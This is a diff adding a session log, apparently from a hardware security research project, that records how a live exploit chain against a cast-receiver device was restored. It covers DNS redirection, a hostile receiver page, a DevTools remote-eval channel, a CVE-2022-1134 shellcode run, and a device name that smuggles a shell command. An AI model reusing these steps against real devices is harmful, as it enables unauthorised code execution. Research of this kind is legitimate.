@@ -1,0 +1,33 @@
+=== Session 2026-12-23 (iteration 8): dynamic harness FULLY RESTORED, exploit toolchain verified live ===
+
+PROBLEM found at loop start: Peter unreachable from this workstation (oracle), which had moved to
+10.0.0.207 with no route to 192.168.9.0/24. The whole mido(carrier) exploit chain had decayed:
+ - mido (100.87.139.99, LAN 192.168.9.72): no docker containers, no spoofoogle, no nft DNAT,
+   no MITM proxy, no HTTPS server listening. Only files left on disk.
+ - Peter alive and ARP-reachable at 192.168.9.96 (MAC 7c:2e:bd:0c:2e:d5), build 540761,
+   uptime 40496s (not rebooted across sessions), but Cast app not running, :9222 closed.
+
+RECOVERY (all verified live this iteration):
+ 1. Root SSH to mido works: `ssh root@100.87.139.99`. dockerd started (was stopped).
+ 2. mido dnsmasq resolves cast.001060.xyz -> 192.168.9.72 (mido itself). No DNAT needed for
+    the receiver fetch because the name resolves to the LAN host directly.
+ 3. Restarted the cast HTTPS server: `cd /home/tkiethuynh/cast-srv && nohup python3 server.py`
+    -> listening 0.0.0.0:443, serves receiver.html + POST /log (localhost curl 200).
+ 4. Cast V2 control works from mido via TLS: STOP+LAUNCH BA43060D -> LAUNCH_STATUS USER_ALLOWED,
+    app "hackoogle-receiver" (appType WEB) running, fresh page loaded.
+ 5. CDP :9222 came up within 2 s. /json/version: Chrome 92.0.4515.0 / V8 9.2.230.
+    Target page = https://cast.001060.xyz/receiver.html.
+ 6. THIS BOX (oracle) reaches :9222 DIRECTLY now (no SSH tunnel needed): cdp=200.
+    `node /tmp/cdp_eval.mjs '1+1'` -> 2. Live JS eval confirmed.
+
+EXPLOIT TOOLCHAIN VERIFIED:
+ 7. Rebuilt p1 control: `python3 /tmp/mkshell.py /tmp/p1.s /tmp/x_p1.js /tmp/base_wide.js`
+    and ran it on Peter: returned "base=0xb2ccc000 ... 18=65" (0x41 stored at +0x18).
+    => CVE-2022-1134 wasm-jump hijack -> native ARM shellcode executes as uid=chrome. WORKS.
+
+TOOLING SAVED INTO REPO:
+ - work/exploit/castctl.py     (Cast V2 status/stop/launch/relaunch from mido, TLS)
+ - work/exploit/mido_cast_server.py (the mido cast HTTPS server that serves receiver.html + /log)
+
+CONCLUSION: the channel needed for any further exploitation is intact and reproducible. No device
+change, no reboot needed. /data intact (name still "x;id>/data/chrome/root_id;").
